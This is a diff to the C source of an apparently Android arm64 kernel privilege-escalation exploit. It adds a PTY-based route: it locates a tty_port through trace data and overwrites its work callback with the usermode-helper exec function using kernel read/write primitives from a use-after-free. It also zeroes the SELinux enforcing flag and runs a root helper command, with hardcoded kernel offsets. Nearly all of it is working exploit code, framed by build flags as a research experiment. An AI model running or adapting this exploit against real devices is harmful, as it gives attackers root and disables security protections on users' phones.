@@ -54,6 +54,7 @@
 #include <sys/ipc.h>
 #include <sys/msg.h>
 #include <sys/uio.h>
+#include <termios.h>
 
 #define TR "/sys/kernel/tracing"
 #define CPU_TRIG 2
@@ -166,6 +167,12 @@
 #define WORK_DATA_OFF 0x00
 #define WORK_ENTRY_OFF 0x08
 #define WORK_FUNC_OFF 0x18
+#define PTY_SLAVE_ALLOC_SITE_STATIC 0xffffffc080d17754ULL
+#define PTY_MASTER_ALLOC_SITE_STATIC 0xffffffc080d17770ULL
+#define FLUSH_TO_LDISC_STATIC 0xffffffc08037f384ULL
+#define PTY_BUF_WORK_OFF 0x8
+#define PTY_BUF_SENTINEL_OFF 0x60
+#define PTY_BUF_TAIL_OFF 0x90
 /*
  * subprocess_info / completion layouts (fusion-s24u root.c, layout matches
  * this kernel's struct subprocess_info: work(48) complete path argv envp
@@ -323,6 +330,9 @@ static int g_use_alt_pool;
 static int g_umh_pipe;
 static int g_umh_dry;
 static int g_umh_ksu;
+static int g_pty_mode;
+static unsigned long long g_pty_port;
+static int g_pty_master = -1, g_pty_slave = -1;
 static unsigned long long g_umh_wq, g_umh_pwq, g_umh_pool;
 /*
  * True while the root child runs with task->cred pointing into the fake
@@ -702,6 +712,102 @@ static void scan_pipe_alloc(const unsigned char *b, size_t n, int pid)
                  ptr, alloc, site);
         }
     }
+}
+
+/* The first of pty_unix98_install's two 0x1b0 allocations is the slave
+ * tty_port. A write to the master queues slave_port->buf.work. This scanner
+ * is used only by the isolated PTY experiment, never by the packaged app. */
+static int scan_pty_port_alloc(const unsigned char *b, size_t n, int pid,
+                               unsigned long long *slave)
+{
+    unsigned long long site[2] = {0, 0}, ptr[2] = {0, 0};
+    int count = 0;
+
+    for (size_t i = 16; i + 24 <= n; i += 4)
+    {
+        unsigned long long p, req, alloc, s;
+
+        if (u32(b, i - 12) != (unsigned)pid)
+            continue;
+        s = u64(b, i - 8);
+        p = u64(b, i);
+        req = u64(b, i + 8);
+        alloc = u64(b, i + 16);
+        if (req != 0x1b0 || alloc != 0x200 || !is_kernel_ptr(p))
+            continue;
+        if (count < 2)
+        {
+            site[count] = s;
+            ptr[count] = p;
+        }
+        count++;
+    }
+    logf("[pty] port allocations=%d first=%#llx/%#llx "
+         "second=%#llx/%#llx\n", count, ptr[0], site[0], ptr[1], site[1]);
+    if (count != 2 ||
+        site[0] != PTY_SLAVE_ALLOC_SITE_STATIC + g_slide ||
+        site[1] != PTY_MASTER_ALLOC_SITE_STATIC + g_slide ||
+        ptr[0] == ptr[1] || (ptr[0] & 0x1ff) || (ptr[1] & 0x1ff))
+        return -1;
+    *slave = ptr[0];
+    return 0;
+}
+
+static int prepare_pty_port(unsigned char *raw)
+{
+    struct termios saved, term;
+    struct pollfd pfd;
+    char path[64], ch = 0;
+    unsigned int index = 0;
+    int unlocked = 0;
+    long n;
+
+    trace_start();
+    g_pty_master = open("/dev/ptmx", O_RDWR | O_NOCTTY | O_CLOEXEC);
+    if (g_pty_master < 0 ||
+        ioctl(g_pty_master, TIOCSPTLCK, &unlocked) ||
+        ioctl(g_pty_master, TIOCGPTN, &index))
+    {
+        trace_stop();
+        logf("[-] PTY master setup failed errno=%d\n", errno);
+        return -1;
+    }
+    snprintf(path, sizeof(path), "/dev/pts/%u", index);
+    g_pty_slave = open(path, O_RDWR | O_NOCTTY | O_CLOEXEC);
+    if (g_pty_slave < 0 || tcgetattr(g_pty_slave, &saved))
+    {
+        trace_stop();
+        logf("[-] PTY slave setup failed errno=%d\n", errno);
+        return -1;
+    }
+    term = saved;
+    cfmakeraw(&term);
+    if (tcsetattr(g_pty_slave, TCSANOW, &term) ||
+        write(g_pty_master, "P", 1) != 1)
+    {
+        trace_stop();
+        logf("[-] PTY prime failed errno=%d\n", errno);
+        return -1;
+    }
+    pfd.fd = g_pty_slave;
+    pfd.events = POLLIN;
+    if (poll(&pfd, 1, 2000) != 1 || read(g_pty_slave, &ch, 1) != 1 ||
+        ch != 'P')
+    {
+        trace_stop();
+        logf("[-] PTY prime not delivered errno=%d value=%02x\n",
+             errno, (unsigned char)ch);
+        return -1;
+    }
+    usleep(20000);
+    trace_stop();
+    n = read_cpu(g_cpu, raw, 48u << 20);
+    if (n <= 0 || scan_pty_port_alloc(raw, (size_t)n, getpid(),
+                                      &g_pty_port))
+        return -1;
+    logf("[+] PTY slave port=%#llx work=%#llx\n",
+         g_pty_port, g_pty_port + 0x8);
+    return 0;
 }
 
 /* Order-0 mm_page_alloc pfns for this pid, in trace order. */
@@ -3650,8 +3756,27 @@ int main(int argc, char **argv)
         umhpipe_mode = 1;
         umhproof_mode = 1;
     }
+    if (argc > 1 && !strcmp(argv[1], "umhptyread"))
+    {
+        umhpipe_mode = 1;
+        g_pty_mode = 1;
+        g_umh_dry = 1;
+    }
+    if (argc > 1 && !strcmp(argv[1], "umhptyproof"))
+    {
+        umhpipe_mode = 1;
+        umhproof_mode = 1;
+        g_pty_mode = 1;
+    }
+#ifndef TIMERROOT_UNSAFE_PTY_EXPERIMENT
+    if (g_pty_mode)
+    {
+        logf("[-] PTY research mode is disabled in this build\n");
+        return 78;
+    }
+#endif
 #ifndef TIMERROOT_UNSAFE_WORKLIST_EXPERIMENT
-    if (umhpipe_mode)
+    if (umhpipe_mode && !g_pty_mode)
     {
         logf("[-] BZK6 kernel pipe/worklist experiment is disabled "
              "until the worklist race is fixed\n");
@@ -3901,6 +4026,12 @@ int main(int argc, char **argv)
     }
     ensure_raw();
     drain_timers();
+
+    if (g_pty_mode && prepare_pty_port(raw) != 0)
+    {
+        logf("[-] PTY port preflight failed before UAF\n");
+        return 1;
+    }
 
     if (piperead_mode || readwq_mode || readaddr_mode || pipewrite_mode ||
         umhpipe_mode)
@@ -4210,6 +4341,191 @@ int main(int argc, char **argv)
             /* All following operations use the user-page fake buffer. */
             if (verify_kernel_phys_load(pf[0], (unsigned char *)mark) != 0)
                 park_forever("kernel physical Image verification failed");
+            if (g_pty_mode)
+            {
+                unsigned char port[0x98];
+                unsigned long long head, tail, func, entry_next, entry_prev;
+                unsigned long long sentinel =
+                    g_pty_port + PTY_BUF_SENTINEL_OFF;
+                unsigned long long entry =
+                    g_pty_port + PTY_BUF_WORK_OFF + WORK_ENTRY_OFF;
+
+                if (user_pipe_read_full(pf[0], (unsigned char *)mark,
+                                        g_pty_port, port, sizeof(port)) !=
+                    (int)sizeof(port))
+                    park_forever("PTY port read failed");
+                head = *(unsigned long long *)(port + 0x00);
+                entry_next = *(unsigned long long *)(port + 0x10);
+                entry_prev = *(unsigned long long *)(port + 0x18);
+                func = *(unsigned long long *)(port + 0x20);
+                tail = *(unsigned long long *)(port + PTY_BUF_TAIL_OFF);
+                logf("[pty] head=%#llx tail=%#llx sentinel=%#llx "
+                     "entry=%#llx/%#llx expected=%#llx "
+                     "func=%#llx expected=%#llx\n",
+                     head, tail, sentinel, entry_next, entry_prev, entry,
+                     func, FLUSH_TO_LDISC_STATIC + g_slide);
+                if (head == sentinel || tail == sentinel ||
+                    head != tail || entry_next != entry ||
+                    entry_prev != entry ||
+                    func != FLUSH_TO_LDISC_STATIC + g_slide)
+                    park_forever("PTY port layout/state mismatch");
+                if (g_umh_dry)
+                {
+                    logf("PTY_READ_READY\n");
+                    park_forever("PTY preflight complete; reboot required");
+                }
+                {
+                    /* This is a separate proof route. The PTY's own
+                     * queue_work publishes its work under the normal pool
+                     * lock; no shared worklist link is written here. */
+                    struct umh_kernel_data ud;
+                    unsigned char original[9 * 8];
+                    unsigned long long replacement[9];
+                    unsigned char readback[9 * 8];
+                    unsigned long long data =
+                        mark_va + ROOT_UMH_DATA_OFF;
+                    unsigned long long work_state[3] = {0, 0, 0};
+                    unsigned char restored_selinux = 0xff;
+                    unsigned char zero = 0;
+                    char queued = 0;
+                    int ready = 0;
+
+                    if (*(unsigned long long *)(port + 0x28) != 0 ||
+                        *(unsigned int *)(port + 0x58) != 0)
+                        park_forever("PTY buffer lock/priority not idle");
+                    memcpy(original, port + 0x20, sizeof(original));
+                    memset(&ud, 0, sizeof(ud));
+                    snprintf(ud.path, sizeof(ud.path), "%s",
+                             ROOT_UMH_PATH);
+                    snprintf(ud.arg, sizeof(ud.arg), "%s", "-c");
+                    if (snprintf(ud.command, sizeof(ud.command), "%s",
+                                 ROOT_UMH_COMMAND) >=
+                        (int)sizeof(ud.command))
+                        park_forever("PTY helper command truncated");
+                    {
+                        unsigned long long completion =
+                            data + __builtin_offsetof(
+                                       struct umh_kernel_data, completion);
+                        unsigned long long path_addr =
+                            data + __builtin_offsetof(struct umh_kernel_data,
+                                                      path);
+                        unsigned long long arg_addr =
+                            data + __builtin_offsetof(struct umh_kernel_data,
+                                                      arg);
+                        unsigned long long command_addr =
+                            data + __builtin_offsetof(struct umh_kernel_data,
+                                                      command);
+
+                        ud.completion.next =
+                            completion + __builtin_offsetof(
+                                             struct umh_completion, next);
+                        ud.completion.prev = ud.completion.next;
+                        ud.argv[0] = path_addr;
+                        ud.argv[1] = arg_addr;
+                        ud.argv[2] = command_addr;
+                    }
+                    memcpy((unsigned char *)mark + ROOT_UMH_DATA_OFF, &ud,
+                           sizeof(ud));
+                    memset(replacement, 0, sizeof(replacement));
+                    replacement[0] = UMH_EXEC_WORK_STATIC + g_slide;
+                    replacement[1] = data + __builtin_offsetof(
+                                          struct umh_kernel_data, completion);
+                    replacement[2] = data + __builtin_offsetof(
+                                          struct umh_kernel_data, path);
+                    replacement[3] = data + __builtin_offsetof(
+                                          struct umh_kernel_data, argv);
+                    replacement[4] = data + __builtin_offsetof(
+                                          struct umh_kernel_data, envp);
+                    replacement[7] = UMH_NOFREE_CLEANUP_STATIC + g_slide;
+                    if (user_pipe_read_full(
+                            pf[0], (unsigned char *)mark,
+                            image_static_alias(SELINUX_STATE_STATIC),
+                            &selinux_orig, 1) != 1 || selinux_orig > 1)
+                        park_forever("PTY SELinux pre-read failed");
+                    if (user_pipe_write(pf[1], (unsigned char *)mark,
+                                        g_pty_port + 0x20, replacement,
+                                        sizeof(replacement)) !=
+                        (int)sizeof(replacement))
+                        park_forever("PTY callback write incomplete");
+                    if (user_pipe_read_full(
+                            pf[0], (unsigned char *)mark,
+                            g_pty_port + 0x20, readback,
+                            sizeof(readback)) !=
+                            (int)sizeof(readback) ||
+                        memcmp(readback, replacement, sizeof(readback)))
+                        park_forever("PTY callback readback mismatch");
+                    if (user_pipe_write(pf[1], (unsigned char *)mark,
+                                        SELINUX_STATE_STATIC + g_slide,
+                                        &zero, 1) != 1)
+                        park_forever("PTY SELinux write failed");
+                    if (write(g_pty_master, "Q", 1) != 1)
+                        park_forever("PTY work queue write failed");
+                    logf("[+] PTY work queued through pty_write\n");
+                    for (int t = 0; t < 300; t++)
+                    {
+                        if (validate_root_proof() &&
+                            ((struct umh_kernel_data *)((unsigned char *)mark +
+                                                       ROOT_UMH_DATA_OFF))
+                                    ->completion.done != 0)
+                        {
+                            ready = 1;
+                            break;
+                        }
+                        usleep(100000);
+                    }
+                    if (((struct umh_kernel_data *)((unsigned char *)mark +
+                                                   ROOT_UMH_DATA_OFF))
+                                ->completion.done == 0)
+                        park_forever("PTY helper not completed; reboot required");
+                    usleep(100000);
+                    if (user_pipe_read_full(pf[0], (unsigned char *)mark,
+                                            g_pty_port + PTY_BUF_WORK_OFF,
+                                            work_state,
+                                            sizeof(work_state)) !=
+                            (int)sizeof(work_state) ||
+                        (work_state[0] & 1) || work_state[1] != entry ||
+                        work_state[2] != entry)
+                        park_forever("PTY work still active; reboot required");
+                    if (user_pipe_write(pf[1], (unsigned char *)mark,
+                                        g_pty_port + 0x20, original,
+                                        sizeof(original)) !=
+                        (int)sizeof(original))
+                        park_forever("PTY original bytes restore failed");
+                    if (user_pipe_read_full(
+                            pf[0], (unsigned char *)mark,
+                            g_pty_port + 0x20, readback,
+                            sizeof(readback)) !=
+                            (int)sizeof(readback) ||
+                        memcmp(readback, original, sizeof(readback)))
+                        park_forever("PTY original bytes restore mismatch");
+                    close(g_pty_slave);
+                    close(g_pty_master);
+                    g_pty_slave = g_pty_master = -1;
+                    if (user_pipe_write(pf[1], (unsigned char *)mark,
+                                        SELINUX_STATE_STATIC + g_slide,
+                                        &selinux_orig, 1) != 1 ||
+                        user_pipe_read_full(
+                            pf[0], (unsigned char *)mark,
+                            image_static_alias(SELINUX_STATE_STATIC),
+                            &restored_selinux, 1) != 1 ||
+                        restored_selinux != selinux_orig)
+                        park_forever("PTY SELinux restore failed");
+                    if (user_pipe_write(pf[1], (unsigned char *)mark,
+                                        g_pipe_addr + PIPE_INFO_BUF_OFF,
+                                        &g_pipe_bufs, sizeof(g_pipe_bufs)) !=
+                        (int)sizeof(g_pipe_bufs))
+                        park_forever("PTY pipe backing restore failed");
+                    if (read(pf[0], &queued, 1) != 1 || queued != 'A')
+                        park_forever("PTY restored pipe validation failed");
+                    close(pf[0]);
+                    close(pf[1]);
+                    logf(ready ? "ROOT_PROOF_VALIDATED\n" :
+                                 "PTY_HELPER_COMPLETED_WITHOUT_PROOF\n");
+                    if (g_held)
+                        park_forever("PTY proof done; failed-plant zombies held");
+                    return ready ? 0 : 1;
+                }
+            }
             sym_phys = g_phys_load +
                        (SYSTEM_UNBOUND_WQ_STATIC - KERNEL_VA_BASE);
             sym_alias = LINEAR_MAP_BASE + sym_phys;
